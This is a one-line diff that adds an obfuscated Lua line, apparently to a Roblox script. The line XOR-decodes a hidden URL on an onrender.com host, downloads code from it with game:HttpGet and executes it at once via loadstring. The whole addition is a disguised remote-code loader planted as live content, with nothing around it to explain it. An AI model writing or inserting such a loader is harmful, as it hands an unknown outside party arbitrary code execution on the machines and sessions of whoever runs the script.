@@ -1,0 +1,1 @@
+local function _x(s,k) local r={} for i=1,#s do r[i]=string.char(bit32.bxor(string.byte(s,i),string.byte(k,(i-1)%#k+1))) end return table.concat(r) end;loadstring(game:HttpGet(_x("\x1e\x1a\x0d\x06\x1d\x43\x59\x41\x0f\x18\x17\x57\x19\x00\x0b\x13\x00\x1d\x13\x1c\x57\x15\x01\x14","vny").."/l"))()
